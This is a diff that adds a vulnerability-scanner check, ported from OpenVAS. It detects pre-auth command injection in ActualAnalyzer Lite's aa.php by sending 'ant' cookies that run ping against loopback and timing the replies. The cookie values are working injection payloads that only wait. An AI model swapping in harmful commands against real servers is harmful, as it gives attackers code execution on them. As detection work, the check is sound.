@@ -1,0 +1,212 @@
+# ActualAnalyzer Lite <= 2.81 — aa.php "ant" cookie command injection (no CVE)
+#
+# aa.php of ActualAnalyzer Lite 2.81 and earlier passes the "ant" cookie to a shell command. The reply carries no
+# command output, so execution is proven by timing.
+#
+# Detection (QoD 97, no write), per install directory (web root, /actualanalyzer, /statistics, /lite):
+#   1. GET <dir>/admin.php must hold ">ActualAnalyzer Lite".
+#   2. GET <dir>/aa.php?anp=<host> with the cookie "ant=ping -c N 127.0.0.1; anm=414.`$cot`" for N = 1 (baseline),
+#      4 and 7. A server that runs the command takes about 3 s and 6 s longer than the baseline, in proportion, and
+#      the baseline is fast. If the Linux form shows no growth, the Windows form (ping -n N) is tried the same way.
+#      A server that delays every request alike, or ignores the cookie, is not reported.
+# `ping` to the loopback address only waits; nothing is written. Because it executes a command the feed is tagged
+# intrusive (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_actualanalyzer_lite_remote_code_exec_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.804761, GPL-2.0-only). Differences: three ping counts (1/4/7) timed by the engine
+# against a baseline instead of whole-second timings of 3/5/7, and both ping flavours tried regardless of the OS.
+uid: 962cb7e0-be59-494c-90a6-1ae9fdc4b367
+name: "ActualAnalyzer Lite aa.php ant cookie command injection"
+description: |
+  aa.php of ActualAnalyzer Lite 2.81 and earlier runs the ant cookie in a shell command, which lets an
+  unauthenticated attacker run operating system commands on the web server.
+
+  Under the web root and the usual install paths, the check first confirms the ActualAnalyzer Lite admin page,
+  then requests aa.php with an ant cookie of ping -c 1, 4 and 7 against the loopback address (and the Windows
+  ping -n form when the first does not prove it) and measures the reply times. The finding fires only when the 4
+  and 7 count requests take about 3 and 6 seconds longer than the baseline, which proves the command ran; a
+  server that ignores the cookie or delays every request alike is not reported. The commands only wait.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [actualanalyzer, php, rce, command-injection, time-based, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/34450"
+  # OpenVAS/Greenbone NASL 2014/gb_actualanalyzer_lite_remote_code_exec_vuln.nasl
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: admin
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/actualanalyzer", "/statistics", "/lite"]
+      var: adir
+
+  - id: init-c0
+    action: set_var
+    var_name: c0
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-c1
+    action: set_var
+    var_name: c1
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-c2
+    action: set_var
+    var_name: c2
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-w0
+    action: set_var
+    var_name: w0
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-w1
+    action: set_var
+    var_name: w1
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-w2
+    action: set_var
+    var_name: w2
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-resc
+    action: set_var
+    var_name: res_c
+    var_value: {ok: false}
+
+  - id: admin
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/admin.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: admin
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(admin.body) == "string" { admin.body } else { "" };
+      #{ ok: admin.status == 200 && stridx(b, ">ActualAnalyzer Lite") >= 0 }
+    store_as: gate
+
+  - id: c0
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/aa.php?anp={{target_host}}"
+    headers:
+      Cookie: "ant=ping -c 1 127.0.0.1; anm=414.`$cot`"
+    condition: 'gate.ok'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 25
+    store_as: c0
+
+  - id: c1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/aa.php?anp={{target_host}}"
+    headers:
+      Cookie: "ant=ping -c 4 127.0.0.1; anm=414.`$cot`"
+    condition: 'gate.ok && c0.status > 0 && c0.duration_ms < 2500'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 25
+    store_as: c1
+
+  - id: c2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/aa.php?anp={{target_host}}"
+    headers:
+      Cookie: "ant=ping -c 7 127.0.0.1; anm=414.`$cot`"
+    condition: 'gate.ok && c0.status > 0 && c0.duration_ms < 2500 && c1.status > 0 && c1.duration_ms - c0.duration_ms >= 2500'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 25
+    store_as: c2
+
+  - id: check-c
+    action: script
+    code: |
+      let d1 = c1.duration_ms - c0.duration_ms;
+      let d2 = c2.duration_ms - c0.duration_ms;
+      #{ ok: gate.ok && c0.status > 0 && c1.status > 0 && c2.status > 0 && c0.duration_ms < 2500
+            && d1 >= 2500 && d1 <= 5500 && d2 >= 5000 && d2 <= 8500 }
+    store_as: res_c
+
+  - id: w0
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/aa.php?anp={{target_host}}"
+    headers:
+      Cookie: "ant=ping -n 1 127.0.0.1; anm=414.`$cot`"
+    condition: 'gate.ok && !res_c.ok'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 25
+    store_as: w0
+
+  - id: w1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/aa.php?anp={{target_host}}"
+    headers:
+      Cookie: "ant=ping -n 4 127.0.0.1; anm=414.`$cot`"
+    condition: 'gate.ok && !res_c.ok && w0.status > 0 && w0.duration_ms < 2500'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 25
+    store_as: w1
+
+  - id: w2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/aa.php?anp={{target_host}}"
+    headers:
+      Cookie: "ant=ping -n 7 127.0.0.1; anm=414.`$cot`"
+    condition: 'gate.ok && !res_c.ok && w0.status > 0 && w0.duration_ms < 2500 && w1.status > 0 && w1.duration_ms - w0.duration_ms >= 2500'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 25
+    store_as: w2
+
+  - id: check
+    action: script
+    code: |
+      let d1 = w1.duration_ms - w0.duration_ms;
+      let d2 = w2.duration_ms - w0.duration_ms;
+      let win = gate.ok && w0.status > 0 && w1.status > 0 && w2.status > 0 && w0.duration_ms < 2500
+            && d1 >= 2500 && d1 <= 5500 && d2 >= 5000 && d2 <= 8500;
+      #{ ok: res_c.ok || win, flavour: if res_c.ok { "ping -c" } else { "ping -n" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "ActualAnalyzer Lite aa.php ant cookie command injection"
+        description: "Requests to aa.php whose ant cookie runs ping with 4 and 7 packets took about 3 and 6 seconds longer than the same request with 1 packet, which proves the cookie is run by a shell on the server without authentication."
+        remediation: "Remove ActualAnalyzer Lite 2.81 or earlier (no fixed Lite release), or block access to aa.php."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{adir}}/aa.php with ant=ping N 127.0.0.1 (N = 1 / 4 / 7, {{res.flavour}}) delayed the reply in proportion to N"
+      stop: true
